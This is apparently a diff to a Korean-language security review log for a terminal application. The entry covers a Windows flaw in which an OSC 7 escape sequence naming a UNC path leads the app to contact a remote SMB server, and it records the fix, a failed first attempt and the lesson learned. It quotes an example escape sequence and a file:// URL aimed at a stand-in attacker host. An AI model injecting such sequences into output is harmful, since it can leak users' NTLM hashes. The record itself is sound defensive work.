@@ -2413,5 +2413,6 @@
 - 언제: 2026-12-10, #1151 PR 보안 검토(코드 읽기, 윈도우에서 재지 않음)
 - 증상: 화면에 찍힌 글이 `ESC ] 7 ; kitty-shell-cwd://localhost//attacker.example/share BEL`(또는 `file://localhost/%2F%2Fattacker.example/share`)을 담으면, 윈도우에서 앱이 `//attacker.example/share`를 UNC 경로로 읽고 폴더인지 본다(`osc7_is_local`의 `is_dir`). 그때 그 서버에 SMB로 붙어 사용자의 NTLM 해시가 나갈 수 있다
 - 까닭: OSC 7은 셸이 아닌 아무 프로그램(`cat`한 파일, ssh 너머 서버)도 보낼 수 있다. UNC를 거르는 일은 PowerShell 셸 통합 스크립트에만 있었고, 앱의 `drive_path`는 `/C:/x`만 바꾸고 나머지는 그대로 넘겼다. 윈도우 빌드가 생긴 때(#1148)부터 있던 길이다
-- 고침: 윈도우에서는 드라이브 글자로 시작하는 경로(`/C:`, `/C:/…`)만 받고 나머지(UNC, `/\서버\공유`, `//?/…`, `//./…`, `/Users/…`)는 신호를 버린다(`notify.rs`의 `drive_path`가 `Option`을 돌려줌, 시험 `osc7_windows_paths_must_start_with_a_drive`). 고친 부분만 되돌리면 시험이 `left: Some("/Users/me"), right: None`으로 실패한다
+- 고침: 앱이 작업 폴더로 받기 직전(`osc7_is_local`)에 윈도우에서는 드라이브 글자로 시작하는 경로(`C:`, `C:/…`, `C:\…`)인지 보고, 아니면(UNC, `/\서버\공유`, `\\?\`, `\\.\`, `/Users/…`) 폴더인지 보지도 않고 버린다(`windows_drive_path`, 시험 `windows_osc7_cwd_must_start_with_a_drive`). 고친 부분만 되돌리면 이 시험이 실패한다
+- 헛디딘 것: 처음에는 파서(`notify.rs`의 `drive_path`)에서 드라이브가 아닌 경로를 모두 버렸다. 그러자 윈도우 CI에서 다른 호스트가 보낸 유닉스 경로를 신호로 넘기는지 보는 기존 시험 다섯이 실패했다(`left: [], right: [Cwd { host: "mac.local", … }]`). 다른 호스트의 경로는 앱이 어차피 버리므로 신호는 그대로 두고, 위험한 일(`is_dir`)을 하는 자리에서 거르는 쪽으로 옮겼다
 - 배운 것: 믿을 수 없는 입력의 경계는 보내는 쪽(셸 스크립트)이 아니라 받는 쪽(앱)에 둔다. 경로를 "보기만" 하는 호출(`is_dir`, `canonicalize`)도 윈도우에서는 네트워크 접속이 된다(ADR-119의 `file://` 경계와 같은 일)
